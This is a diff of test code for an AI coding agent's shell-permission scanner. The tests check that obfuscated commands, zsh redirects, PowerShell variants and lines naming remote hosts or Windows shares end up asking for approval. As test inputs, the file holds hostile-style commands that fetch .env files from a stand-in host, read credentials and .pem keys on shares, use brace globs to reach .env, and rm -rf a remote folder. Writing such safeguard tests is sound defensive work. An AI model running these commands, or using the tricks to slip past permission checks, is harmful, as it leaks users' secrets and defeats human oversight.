+    "grep --file list a.txt",
+    "grep --fi list a.txt",
+    "grep --exclude-from=list KEY a.txt",
+    "grep --exclude-from list KEY a.txt",
+    "grep --recursive KEY src",
+    "grep --directories=recurse KEY src",
+    "grep -R KEY src",
+    "wc --files0-from=list",
+    "wc --files0-from list",
+    "wc --files0 list",
+    "ls -R src",
+    "ls -laR src",
+    "ls --recursive src",
+    // An option the scan does not know.
+    "cat --any=list",
+    "grep --any ../list KEY a.txt",
+    "head --any=../list",
+    "tail -n5 --any=/list",
+  ]
+  it.live(
+    "a command with an option that may name a file or go through a folder, only as written",
+    () =>
+      inEach(["bash", "zsh"], (name) =>
+        Effect.gen(function* () {
+          for (const command of reaching) {
+            const request = (yield* asks(command)).at(-1)!
+            expect([name, command, request.always, request.metadata.exact]).toEqual([name, command, [command], command])
+          }
+          // `grep` and `wc` without them, and options that only change how something is printed.
+          for (const command of ["grep -n -A 3 KEY a.txt", "wc -l a.txt", "cut -d: -f1 a.txt", "ls -la --all src"]) {
+            const request = (yield* asks(command)).at(-1)!
+            expect([name, command, request.always]).toEqual([name, command, [`${command.split(" ")[0]} *`]])
+          }
+        }),
+      ),
+    60_000,
+  )
+
+  it.live(
+    "under PowerShell a cmdlet with an option that may go through a folder or has its value joined, only as written",
+    () =>
+      inEach(["pwsh"], () =>
+        Effect.gen(function* () {
+          for (const command of [
+            "Get-Content -Path:../a.txt",
+            "Get-Content -LiteralPath:../a.txt",
+            "Get-Content -LiteralPath ../a.txt",
+            "Get-Content -Path ../a.txt",
+            "Get-ChildItem -rec src",
+            "Get-ChildItem -s src",
+            "Get-ChildItem -Depth 2 src",
+            "Get-ChildItem -FollowSymlink src",
+          ]) {
+            const request = (yield* asks(command)).at(-1)!
+            expect([command, request.always, request.metadata.exact]).toEqual([command, [command], command])
+          }
+        }),
+      ),
+    60_000,
+  )
+
+  // Each of these with every listed command and `npm test` saved.
+  const saved = [...BashArity.ANY].map((name) => `${name} *`).concat("npm test")
+  const more = [
+    // Loops and other statements around a command, and a test before it.
+    "for PATH in bin; do cat a; done",
+    "for PATH in bin; do git status; done",
+    "select PATH in bin; do cat a; done",
+    "for x in '$(date)'; do echo ${x@P}; done",
+    "for x in '$(date)'; do git status ${x@P}; done",
+    "for x in 'a[$(date)]'; do echo $((x)); done",
+    "for x in 'a[$(date)]'; do echo ${y:x}; done",
+    "for x in -r; do grep $x KEY .; done",
+    "while cat a; do cat a; done",
+    "if cat a; then cat b; fi",
+    "case x in x) cat a;; esac",
+    "{ cat a; }",
+    "(cat a)",
+    "! cat a",
+    "[[ -v 'a[$(date)]' ]]; echo a",
+    "[[ 'a[$(date)]' -eq 1 ]]; echo a",
+    "[[ -f a ]] && cat a",
+    // Words the shell makes something else of.
+    "echo ${a:='$(date)'} ${a@P}",
+    "echo $((a['$(date)']))",
+    "echo ${a['$(date)']}",
+    "echo /etc/*",
+    "echo ~/.*",
+    "dirname /etc/*",
+    "echo $HOME",
+    "echo é",
+    "cat a\u00a0",
+    "grep {root,/etc/hosts}",
+    "grep {-r,KEY} .",
+    "grep /etc/host*",
+    "grep *",
+    "grep ~/.config/a",
+    'grep "${x:--r}" KEY .',
+    "grep ${x:=root /etc/hosts}",
+    "grep -n\\\nr KEY .",
+    "cat .e\\\nnv",
+    "echo a # b",
+    "cat a &",
+    // A changed folder, for a command that opens no file too.
+    "cd src && git status",
+    "cd src && pwd",
+    "pushd src; git status",
+    "cd src && npm test",
+    "cd src; npm test",
+    "git status 2>&1",
+  ]
+  const same = [
+    "git status",
+    "git status -sb",
+    "grep -n foo src/a.ts",
+    "grep -n 'foo bar' src/a.ts",
+    "cat a.txt | head -20",
+    "ls src && pwd",
+    "ls src; cat a.txt || echo none",
+    "npm test && git status",
+    "npm test | tail -5",
+    "cd . && npm test",
+    'echo "a (b) * #"',
+  ]
+  it.live(
+    "a saved answer counts only for a line of plain words",
+    () =>
+      inEach(["bash", "zsh"], () =>
+        Effect.gen(function* () {
+          const { directory } = yield* InstanceState.context
+          const stopped = Effect.fnUntraced(function* (lines: readonly string[]) {
+            const found: string[] = []
+            for (const line of lines) if (stops(yield* asks(line), saved)) found.push(line)
+            return found
+          })
+          expect(yield* stopped(more)).toEqual(more)
+          const full = typed(directory)
+          // As Git Bash writes a folder of Windows itself.
+          const mounted = full.replace(/^([A-Za-z]):/, (_, drive: string) => `/${drive.toLowerCase()}`)
+          for (const folder of [full, mounted])
+            expect(yield* stopped([...same, `cd ${folder} && npm test`, `cd ${folder}; npm test`])).toEqual([])
+          for (const folder of [`${full}/src`, `${mounted}/src`, path.posix.dirname(full), "/tmp"])
+            expect(yield* stopped([`cd ${folder} && npm test`])).toEqual([`cd ${folder} && npm test`])
+        }),
+      ),
+    120_000,
+  )
+
+  it.live(
+    "under PowerShell a saved answer counts only for a line of plain words",
+    () =>
+      inEach(["pwsh"], () =>
+        Effect.gen(function* () {
+          const { directory } = yield* InstanceState.context
+          const lines = [
+            "Write-Output \u201ca\u201d",
+            "Write-Output 'a\u2019 ; Get-Date ; \u2018b'",
+            `cd ${path.join(directory, "src")}; Get-Location`,
+            "Get-Content \u2013LiteralPath a.txt",
+            "Get-ChildItem \u2013Recurse",
+            "foreach ($p in 1) { Get-Content a.txt }",
+            "Set-Location src; Get-Location",
+            // PowerShell joins these to one word.
+            "Get-Content .'e'nv",
+            "Get-Content .'.'/x",
+            'Get-Content src/"a.txt"',
+          ]
+          const names = ["Get-ChildItem", "Get-Content", "Get-Location", "Select-String", "Write-Output"]
+          const cmdlets = names.map((name) => `${name} *`)
+          const stopped: string[] = []
+          for (const line of [
+            ...lines,
+            "Get-Content a.txt | Select-String x",
+            "Get-ChildItem -Name src; Get-Location",
+            "Get-Content 'a b.txt' -Tail 5",
+            `cd ${directory}; Get-Location`,
+          ])
+            if (stops(yield* asks(line), cmdlets)) stopped.push(line)
+          expect(stopped).toEqual(lines)
+        }),
+      ),
+    60_000,
+  )
+
+  it.live("a line of many spaces is read in time", () =>
+    inEach(["bash"], () =>
+      Effect.gen(function* () {
+        const start = performance.now()
+        yield* asks(`cat a${" ".repeat(100_000)}b`)
+        expect(performance.now() - start).toBeLessThan(5_000)
+      }),
+    ),
+  )
+
+  it.live("under cmd a saved answer counts only for a line of plain words", () =>
+    inEach(["cmd"], () =>
+      Effect.gen(function* () {
+        const { directory } = yield* InstanceState.context
+        const lines = [
+          "echo 'x & ver'",
+          "echo 'a | ver'",
+          "echo %PATH:~0,1%",
+          "echo a^b",
+          "cd.. && echo c",
+          `cd ${path.join(directory, "src")} && echo c`,
+        ]
+        const stopped: string[] = []
+        for (const line of [...lines, 'echo "a b" & echo c', 'echo "a b" && echo c', `cd ${directory} && echo c`])
+          if (stops(yield* asks(line), saved)) stopped.push(line)
+        expect(stopped).toEqual([...lines, 'echo "a b" & echo c'])
+      }),
+    ),
+  )
+
+  it.live("a command in another folder of the repository, with that folder", () =>
+    inEach(["bash", "zsh"], () =>
+      Effect.gen(function* () {
+        const { directory } = yield* InstanceState.context
+        yield* Effect.promise(() => fs.mkdir(path.join(directory, "src")))
+        const requests: Request[] = []
+        const ask = (request: Request) => Effect.sync(() => void requests.push(request))
+        for (const command of ["npm test", "git status"]) {
+          yield* run({ command, workdir: "src" }, { ...ctx, ask })
+          const request = requests.pop()!
+          expect(request.patterns).toEqual([command])
+          expect(request.always).toEqual([`(in src) ${command}`])
+          expect(PermissionPolicy.asked(request)).toEqual([`(in src) ${command}`])
+          expect(stops([request], saved)).toBe(true)
+          yield* run({ command, workdir: directory }, { ...ctx, ask })
+          expect(stops([requests.pop()!], saved)).toBe(false)
+        }
+      }),
+    ),
+  )
+
+  it.live("a test asks where bash works out more than its words", () =>
+    inEach(["bash", "zsh"], () =>
+      Effect.gen(function* () {
+        const requests: Request[] = []
+        const patterns = Effect.fnUntraced(function* (command: string) {
+          requests.length = 0
+          yield* run({ command }, { ...ctx, ask: (request: Request) => Effect.sync(() => void requests.push(request)) })
+          return requests.flatMap((request) => request.patterns)
+        })
+        for (const command of [
+          "[[ -v 'a[$(date)]' ]]",
+          "[[ 'a[$(date)]' -eq 1 ]]",
+          "[[ $A == b ]]",
+          "((A=1))",
+          "for ((A;A<2;A++)); do [ -f a.txt ]; done",
+          "for x in 'a[$(date)]'; do [[ x -eq 1 ]]; done",
+        ])
+          expect([command, (yield* patterns(command)).length]).toEqual([command, 1])
+        expect(yield* patterns("case $((a['$(date)'])) in *) ;; esac")).toEqual([
+          "case $((a['$(date)'])) in *) ;; esac",
+        ])
+        expect(yield* patterns("[ -f a.txt ]")).toEqual([])
+        expect(yield* patterns("[[ ! -d src ]] && ls")).toEqual(["ls"])
+      }),
+    ),
+  )
+
+  it.live(
+    "in Manual a command of the shell itself, only as written",
+    () =>
+      inEach(["bash", "zsh"], () =>
+        Effect.gen(function* () {
+          const saved = Effect.fnUntraced(function* (command: string) {
+            const requests = yield* asks(command, { manual: () => Effect.succeed(true) })
+            expect(requests.map((request) => request.patterns)).toEqual([[command]])
+            return requests[0].always
+          })
+          expect(yield* saved("cd .")).toEqual(["cd ."])
+          expect(yield* saved("# note")).toEqual(["# note"])
+          expect(yield* saved("# note *")).toEqual([])
+          expect(yield* saved("#unread note")).toEqual([])
+        }),
+      ),
+    60_000,
+  )
 })
 
 describe("tool.shell statements the scan cannot read", () => {
@@ -2485,6 +3825,44 @@ describe("tool.shell statements the scan cannot read", () => {
     }),
   )
 
+  // zsh writes over a file with `>!` as it does with `>|`; to bash the `!` is the file's name.
+  it.live("asks edit, and for its folder, for the file zsh's >! writes", () =>
+    Effect.gen(function* () {
+      for (const item of yield* standIns()) {
+        yield* withShell(
+          item,
+          Effect.gen(function* () {
+            const tmp = yield* tmpdirScoped({ git: true })
+            const outside = yield* tmpdirScoped()
+            const file = path.join(outside, "x").replaceAll("\\", "/")
+            yield* runIn(
+              tmp,
+              Effect.gen(function* () {
+                const zsh = item.label === "zsh"
+                for (const [command, written] of [
+                  ["echo a >! .env", ".env"],
+                  ["echo a >>! .env", ".env"],
+                  ["echo a &>! .env", ".env"],
+                  ["echo a >!.env", ".env"],
+                  [`echo a >! ${file}`, file],
+                ] as const) {
+                  const requests: Request[] = []
+                  yield* run({ command }, record(requests))
+                  const edits = requests.filter((r) => r.permission === "edit").flatMap((r) => r.patterns)
+                  expect({
+                    command,
+                    edits: edits.some((name) => path.resolve(tmp, name) === path.resolve(tmp, written)),
+                    folder: requests.some((r) => r.permission === "external_directory"),
+                  }).toEqual({ command, edits: zsh, folder: zsh && written === file })
+                }
+              }),
+            )
+          }),
+        )
+      }
+    }),
+  )
+
   it.live("leaves commands the scan reads in full as they were", () =>
     Effect.gen(function* () {
       for (const item of yield* standIns()) {
@@ -2526,42 +3904,45 @@ describe("tool.shell statements the scan cannot read", () => {
     }),
   )
 
-  it.live("asks under read for an environment file a brace or zsh glob names, and for a linked file's real folder", () =>
-    Effect.gen(function* () {
-      for (const item of yield* standIns()) {
-        yield* withShell(
-          item,
-          Effect.gen(function* () {
-            const tmp = yield* tmpdirScoped({ git: true })
-            const outside = yield* tmpdirScoped()
-            yield* Effect.promise(async () => {
-              await Bun.write(path.join(tmp, ".env"), "PLACEHOLDER=1")
-              await Bun.write(path.join(outside, "secret.txt"), "placeholder")
-              await fs.symlink(path.join(outside, "secret.txt"), path.join(tmp, "keylink"))
-            })
-            yield* runIn(
-              tmp,
-              Effect.gen(function* () {
-                for (const command of ["cat .e{n,}v", "cat {.env,}", "cat .e{a..z}v"]) {
+  it.live(
+    "asks under read for an environment file a brace or zsh glob names, and for a linked file's real folder",
+    () =>
+      Effect.gen(function* () {
+        for (const item of yield* standIns()) {
+          yield* withShell(
+            item,
+            Effect.gen(function* () {
+              const tmp = yield* tmpdirScoped({ git: true })
+              const outside = yield* tmpdirScoped()
+              yield* Effect.promise(async () => {
+                await Bun.write(path.join(tmp, ".env"), "PLACEHOLDER=1")
+                await Bun.write(path.join(outside, "secret.txt"), "placeholder")
+                await fs.symlink(path.join(outside, "secret.txt"), path.join(tmp, "keylink"))
+              })
+              yield* runIn(
+                tmp,
+                Effect.gen(function* () {
+                  for (const command of ["cat .e{n,}v", "cat {.env,}", "cat .e{a..z}v"]) {
+                    const requests: Request[] = []
+                    yield* run({ command }, record(requests))
+                    expect([
+                      command,
+                      requests.filter((r) => r.permission === "read").flatMap((r) => r.patterns),
+                    ]).toEqual([command, expect.arrayContaining([".env"])])
+                  }
                   const requests: Request[] = []
-                  yield* run({ command }, record(requests))
-                  expect([command, requests.filter((r) => r.permission === "read").flatMap((r) => r.patterns)]).toEqual(
-                    [command, expect.arrayContaining([".env"])],
-                  )
-                }
-                const requests: Request[] = []
-                yield* run({ command: "git log --stdin < keylink" }, record(requests))
-                expect(
-                  requests.find((r) => r.permission === "external_directory")?.patterns.some((p) =>
-                    p.startsWith(glob(FSUtil.realpath(outside))),
-                  ),
-                ).toBe(true)
-              }),
-            )
-          }),
-        )
-      }
-    }),
+                  yield* run({ command: "git log --stdin < keylink" }, record(requests))
+                  expect(
+                    requests
+                      .find((r) => r.permission === "external_directory")
+                      ?.patterns.some((p) => p.startsWith(glob(FSUtil.realpath(outside)))),
+                  ).toBe(true)
+                }),
+              )
+            }),
+          )
+        }
+      }),
   )
 })
 
@@ -2571,7 +3952,9 @@ describe("permission for statements the scan cannot read", () => {
     expect(Permission.evaluate("bash", UNREAD + "git log -1 --version", rules).action).toBe("ask")
     expect(Permission.evaluate("bash", "git log -1 --version", rules).action).toBe("allow")
     expect(Permission.evaluate("bash", UNREAD + "x", Permission.fromConfig({ bash: "allow" })).action).toBe("ask")
-    expect(Permission.evaluate("bash", UNREAD + "x", Permission.fromConfig({ bash: { "*": "deny" } })).action).toBe("deny")
+    expect(Permission.evaluate("bash", UNREAD + "x", Permission.fromConfig({ bash: { "*": "deny" } })).action).toBe(
+      "deny",
+    )
     expect(
       Permission.evaluate("bash", UNREAD + "x", Permission.fromConfig({ bash: { [UNREAD + "*"]: "allow" } })).action,
     ).toBe("allow")
@@ -2627,6 +4010,7 @@ describe("tool.shell abort", () => {
           })
           expect(result.output).toContain("shell tool terminated command after exceeding timeout")
           expect(result.output).toContain("retry with a larger timeout value in milliseconds")
+          expect(result.metadata).toMatchObject({ exit: null, timedOut: true })
         }),
       ),
     15_000,
@@ -2821,6 +4205,175 @@ describe("tool.shell truncation", () => {
         expect(lines[lineCount - 1]).toBe(String(lineCount))
       }),
     ),
+  )
+})
+
+// Windows signs in to another computer with the person's account to look for a file there, so before a line is allowed
+// nothing may look for one: neither the scan nor a program it starts.
+describe("tool.shell before a line that names another computer is allowed", () => {
+  // What the line's first question is, and what was looked for until then.
+  const before = Effect.fnUntraced(function* (args: Tool.InferParameters<typeof ShellTool>) {
+    const names: string[] = []
+    const requests: Array<Omit<PermissionV1.Request, "id" | "sessionID" | "tool">> = []
+    const look = (files: readonly string[]) => Effect.sync(() => files.forEach((file) => FSUtil.normalizePath(file)))
+    const bash = yield* initShell()
+    yield* noted(
+      names,
+      bash
+        .execute(args, {
+          ...capture(requests, new Error("Not allowed.")),
+          assertReadable: (input) => look(input.files),
+          assertWritable: (input) => look([...input.files, ...(input.git ?? []).flatMap((item) => item.paths)]),
+          assertGitReadable: (input) =>
+            look([input.cwd, ...(input.args ?? []).map((arg) => path.resolve(input.cwd, arg))]),
+          heldRules: (permission) =>
+            Effect.succeed(
+              ["*", "//made-up-host/share/private/*", "//made-up-host/share/folder/*"].map((pattern) => ({
+                permission,
+                pattern,
+                action: "ask" as const,
+              })),
+            ),
+        })
+        .pipe(Effect.exit),
+    )
+    return { names, asked: requests[0] }
+  })
+
+  // Lines with a web address, where `{host}` is a computer that is none.
+  const ADDRESSES = {
+    all: [
+      "curl https://{host}/a/b",
+      "curl -o out.txt https://{host}/a/b.txt",
+      "wget https://{host}/a/.env",
+      "git clone https://{host}/a/b.git",
+      "git clone ssh://git@{host}/a/b.git",
+      "git clone git@{host}:a/b.git",
+      "git ls-remote https://{host}/a/b.git",
+    ],
+    bash: ["X=https://{host}/a/b; curl $X", "echo 'https://{host}/a' > a.md", "open https://{host}/a"],
+    ps: ["Start-Process https://{host}/a", "iwr https://{host}/a/b -OutFile b.txt", "start https://{host}/a"],
+    cmd: ["start https://{host}/a", 'start "" https://{host}/a/b'],
+  }
+  // Lines with a file on a share, which is a path outside.
+  const SHARES = {
+    all: [
+      "cat //{host}/share/a.txt",
+      "cat //{host}/share/private/.env",
+      "cat //{host}/share/*.txt",
+      "cat //{host}/share/*/credentials",
+      "cp src/a.ts //{host}/share/folder",
+      "cd //{host}/share",
+      "git diff //{host}/share/a.txt src/a.ts",
+    ],
+    bash: [
+      "ls //{host}",
+      "ls -R //{host}/share/folder",
+      "grep -r x //{host}/share",
+      "find //{host}/share -name '*.pem'",
+      "cat '\\\\{host}\\share\\a.txt'",
+      "cat '\\\\?\\UNC\\{host}\\share\\a.txt'",
+      "cat '/\\{host}/share/a.txt'",
+      "cat //{host}/other/../share/a.txt",
+      "cd //{host} && cat share/a.txt",
+      "cat < //{host}/share/a.txt",
+      "cat < //{host}/share/*.txt",
+      "echo x > //{host}/share/a.txt",
+      "echo x | tee //{host}/share/a.txt",
+      "rm -rf //{host}/share/folder",
+      "cd //{host}/share && cat *.txt credentials",
+      "cd //{host}/share && git status",
+      "X=//{host}/share; cat $X/.env",
+      "bash -c 'cat //{host}/share/.env'",
+      "tar czf a.tgz --directory=//{host}/share .",
+      "cat link/a.txt",
+      "cat link/*.txt",
+      "cd link && ls",
+      "cat lin*/a.txt",
+    ],
+    ps: [
+      "Get-Content \\\\{host}\\share\\a.txt",
+      "gc FileSystem::\\\\{host}\\share\\.env",
+      "Copy-Item src\\a.ts \\\\{host}\\share\\folder",
+      "Set-Content -Path \\\\{host}\\share\\a.txt -Value x",
+      "dir \\\\{host}\\share\\*",
+      "cd \\\\{host}\\share; cat a.txt",
+      "cat link\\a.txt",
+    ],
+    cmd: [
+      "type \\\\{host}\\share\\a.txt",
+      "type \\\\?\\UNC\\{host}\\share\\a.txt",
+      "copy src\\a.ts \\\\{host}\\share\\folder",
+      "dir \\\\{host}\\share",
+      "del \\\\{host}\\share\\*.txt",
+      "type link\\a.txt",
+    ],
+  }
+  // Lines that only leave such a file out, look for its name or tell it.
+  const TOLD = {
+    all: ['git commit -m "reads //{host}/share/private/.env"', "grep -rn x --exclude=//{host}/share/private/.env ."],
+    bash: [
+      "ls -a | grep -v //{host}/share/private/.env",
+      "git ls-files //{host}/share/private/.env",
+      "find . -name //{host}/share/private/.env",
+    ],
+    ps: ["dir | Select-String -NotMatch \\\\{host}\\share\\private\\.env"],
+    cmd: ["dir | findstr /v \\\\{host}\\share\\private\\.env"],
+  }
+  // A program the scan knows nothing of may do anything with a share, and is asked about with the folder's rules.
+  const PROGRAMS = {
+    all: [
+      "robocopy src //{host}/share/private",
+      "git -C //{host}/share/private nothing",
+      "x --to=//{host}/share/private",
+    ],
+    bash: [
+      "//{host}/share/private/x.exe",
+      "env -C //{host}/share/private sh -c 'cat a.txt'",
+      "env -C link sh -c 'cat a.txt'",
+    ],
+    ps: ["robocopy src \\\\{host}\\share\\private /e", "Start-Process \\\\{host}\\share\\private\\x.exe"],
+    cmd: ["robocopy src \\\\{host}\\share\\private /e", "start \\\\{host}\\share\\private"],
+  }
+
+  each("no file is looked for there", (item) =>
+    Effect.gen(function* () {
+      const kind = PS.has(item.label) ? "ps" : item.label === "cmd" ? "cmd" : "bash"
+      const tmp = yield* tmpdirScoped({ git: true })
+      yield* Effect.promise(async () => {
+        await Bun.write(path.join(tmp, "src/a.ts"), "x")
+        if (process.platform === "win32")
+          await fs.symlink("\\\\made-up-host\\share\\folder", path.join(tmp, "link"), "dir")
+      })
+      yield* runIn(
+        tmp,
+        Effect.gen(function* () {
+          // What is looked for on this computer is noted, by the scan and by the programs it starts.
+          expect((yield* before({ command: "cat src/noted.txt" })).names.join("\n")).toContain("noted.txt")
+          expect((yield* before({ command: "git diff src/noted.txt b" })).names).toContain("spawn check-ignore")
+          if (process.platform !== "win32") return
+          const host = (line: string) => line.replaceAll("{host}", "made-up-host")
+          for (const command of [...ADDRESSES.all, ...ADDRESSES[kind]].map(host)) {
+            const { names, asked } = yield* before({ command })
+            expect({ command, names: there(names) }).toEqual({ command, names: [] })
+            expect({ command, folder: asked?.permission === "external_directory" }).toEqual({ command, folder: false })
+          }
+          for (const command of [SHARES, TOLD, PROGRAMS].flatMap((lines) => [...lines.all, ...lines[kind]]).map(host)) {
+            const { names, asked } = yield* before({ command })
+            expect({ command, names: there(names) }).toEqual({ command, names: [] })
+            const named = asked?.patterns.some((pattern) => pattern.includes("made-up-host"))
+            expect({ command, asked: asked?.permission, named }).toEqual({
+              command,
+              asked: "external_directory",
+              named: true,
+            })
+          }
+          const { names, asked } = yield* before({ command: "echo ok", workdir: "//made-up-host/share" })
+          expect(there(names)).toEqual([])
+          expect(asked?.patterns).toEqual(["\\\\made-up-host\\share\\*"])
+        }),
+      )
+    }),
   )
 })
 
